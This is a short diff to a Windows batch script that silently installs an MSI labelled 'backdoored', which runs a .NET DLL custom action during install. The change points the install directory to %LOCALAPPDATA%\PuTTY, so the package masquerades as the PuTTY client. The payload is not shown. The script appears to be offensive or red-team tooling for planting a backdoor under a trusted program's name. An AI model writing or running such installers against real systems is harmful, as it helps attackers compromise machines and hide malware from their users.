@@ -1,3 +1,3 @@
 @echo off
 echo [*] Installing backdoored MSI (runs .NET DLL custom action during install)...
-msiexec /i "%~dp0build\backdoored.msi" ALLUSERS="" /q
+msiexec /i "%~dp0build\backdoored.msi" ALLUSERS="" INSTALLDIR="%LOCALAPPDATA%\PuTTY" /q
